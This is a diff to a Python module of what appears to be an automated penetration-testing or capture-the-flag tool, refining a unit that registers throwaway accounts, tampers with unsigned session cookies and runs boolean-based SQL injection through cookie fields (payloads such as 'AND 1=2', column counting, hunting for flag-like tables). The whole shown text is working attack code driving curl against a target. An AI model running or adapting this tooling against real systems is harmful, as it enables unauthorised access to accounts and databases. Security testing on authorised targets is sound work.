@@ -10,11 +10,12 @@ di sola lettura (GET), payload fissi.
 
 from __future__ import annotations
 
+import base64
 import json
 import random
 import re
 import time
-from urllib.parse import urljoin, urlparse
+from urllib.parse import urljoin
 
 from lampo.config import Level
 from lampo.context import TargetKind
@@ -69,18 +70,17 @@ def _find_register(html: str, base: str) -> str | None:
 
 
 def _target_cookie(jar: dict[str, str]) -> tuple[str, Token] | None:
-    """Il cookie bersaglio: il primo che decodifica a token; preferisci quello con
-    un campo intero (iniettabile/manomettibile)."""
-    fallback: tuple[str, Token] | None = None
+    """Il cookie bersaglio da attaccare. Preferisce i token NON firmati (attaccabili)
+    con un campo intero; un JWT firmato è l'ultima scelta (verrà solo segnalato)."""
+    decoded: list[tuple[str, Token]] = []
     for name, val in jar.items():
         tok = decode_token(val)
-        if tok is None:
-            continue
-        if int_fields(tok.obj):
-            return name, tok
-        if fallback is None:
-            fallback = (name, tok)
-    return fallback
+        if tok is not None:
+            decoded.append((name, tok))
+    if not decoded:
+        return None
+    decoded.sort(key=lambda it: (it[1].signed, not int_fields(it[1].obj)))
+    return decoded[0]
 
 
 # Marker per la SQLi riflessa: uno per contare le colonne, due per delimitare il
@@ -110,6 +110,39 @@ def _rank_flaggy(tables: list[str]) -> list[str]:
     return sorted(tables, key=lambda t: 0 if any(k in t.lower() for k in _FLAGGY) else 1)
 
 
+def _auth_args(ctx) -> list[str]:
+    """Header custom (--header) + basic-auth da --creds, come in web_probe."""
+    args: list[str] = []
+    for h in ctx.config.header or []:
+        args += ["-H", h]
+    if ctx.config.creds and ":" in ctx.config.creds:
+        token = base64.b64encode(ctx.config.creds.encode()).decode()
+        args += ["-H", f"Authorization: Basic {token}"]
+    return args
+
+
+def _curl(ctx, url: str, *, cookie: str | None = None, data: str | None = None) -> list[str]:
+    """Comando curl con -i, contesto di autenticazione (--header/--creds) e proxy
+    sempre applicati, così ogni richiesta (acquisizione e attacco) è coerente."""
+    cmd = ["curl", "-s", "-i"]
+    if data is not None:
+        cmd += ["-d", data]
+    cmd += [url, *_auth_args(ctx), *proxy_args("curl", ctx.config.proxy)]
+    if cookie:
+        cmd += ["--cookie", cookie]
+    return cmd
+
+
+def _body(text: str) -> str:
+    """Il corpo di una risposta curl -i (scarta gli header, che variano per Date/
+    Set-Cookie e falserebbero il confronto boolean)."""
+    for sep in ("\r\n\r\n", "\n\n"):
+        i = (text or "").find(sep)
+        if i != -1:
+            return text[i + len(sep):]
+    return text or ""
+
+
 @register
 class CookieAttackUnit(BaseUnit):
     """Attacco ai cookie di sessione: token non firmato → tampering ID + SQLi."""
@@ -136,21 +169,15 @@ class CookieAttackUnit(BaseUnit):
         port = f":{ctx.config.port}" if ctx.config.port else ""
         return f"http://{ctx.target.raw}{port}/"
 
-    async def _get(self, ctx, url: str, jar: dict[str, str]):
-        cmd = ["curl", "-s", "-i", url, *proxy_args("curl", ctx.config.proxy)]
-        if jar:
-            cmd += ["--cookie", _cookie_header(jar)]
-        return await ctx.runner.run(cmd, timeout=60)
-
     async def _acquire_session(self, ctx) -> tuple[dict[str, str], str] | None:
         base = self._base_url(ctx)
         # Ramo "cookie fornito": l'utente punta --url/--path alla pagina autenticata.
         if ctx.config.cookie:
             jar = _parse_cookie_string(ctx.config.cookie)
-            return (jar, base) if jar else None
+            endpoint = urljoin(base, ctx.config.path) if ctx.config.path else base
+            return (jar, endpoint) if jar else None
 
-        landing = await ctx.runner.run(
-            ["curl", "-s", "-i", base, *proxy_args("curl", ctx.config.proxy)], timeout=60)
+        landing = await ctx.runner.run(_curl(ctx, base), timeout=60)
         if landing.missing:
             return None
         login = _parse_login_form(landing.stdout)
@@ -161,14 +188,10 @@ class CookieAttackUnit(BaseUnit):
         user = f"lampo_{random.randint(100000, 999999)}"
         pw = f"Lampo_{random.randint(100000, 999999)}"
         body = f"{login['user_field']}={user}&{login['pass_field']}={pw}"
-        await ctx.runner.run(
-            ["curl", "-s", "-i", "-d", body + "&register=", reg_url,
-             *proxy_args("curl", ctx.config.proxy)], timeout=60)
+        await ctx.runner.run(_curl(ctx, reg_url, data=body + "&register="), timeout=60)
 
         login_url = urljoin(base, login["action"])
-        res = await ctx.runner.run(
-            ["curl", "-s", "-i", "-d", body + "&login=", login_url,
-             *proxy_args("curl", ctx.config.proxy)], timeout=60)
+        res = await ctx.runner.run(_curl(ctx, login_url, data=body + "&login="), timeout=60)
         if res.missing:
             return None
         jar = _parse_set_cookie(res.stdout)
@@ -194,8 +217,7 @@ class CookieAttackUnit(BaseUnit):
                 seen.add(mutated)
                 j = dict(jar)
                 j[name] = mutated
-                cmd = ["curl", "-s", "-i", endpoint, "--cookie", _cookie_header(j),
-                       *proxy_args("curl", ctx.config.proxy)]
+                cmd = _curl(ctx, endpoint, cookie=_cookie_header(j))
                 res = await ctx.runner.run(cmd, timeout=60)
                 if res.missing:
                     return []
@@ -209,8 +231,7 @@ class CookieAttackUnit(BaseUnit):
         (stdout, cmd) oppure None se curl è assente."""
         j = dict(jar)
         j[name] = encode_token(set_field(tok, field, payload))
-        cmd = ["curl", "-s", "-i", endpoint, "--cookie", _cookie_header(j),
-               *proxy_args("curl", ctx.config.proxy)]
+        cmd = _curl(ctx, endpoint, cookie=_cookie_header(j))
         res = await ctx.runner.run(cmd, timeout=60)
         return None if res.missing else (res.stdout, cmd)
 
@@ -225,7 +246,7 @@ class CookieAttackUnit(BaseUnit):
             rf = await self._inject(ctx, jar, name, tok, field, f"{cur} AND 1=2", endpoint)
             if rt is None or rf is None:
                 return findings
-            boolean_diff = _norm(rt[0]) != _norm(rf[0])
+            boolean_diff = _norm(_body(rt[0])) != _norm(_body(rf[0]))
 
             cols = 0
             for n in range(1, 7):
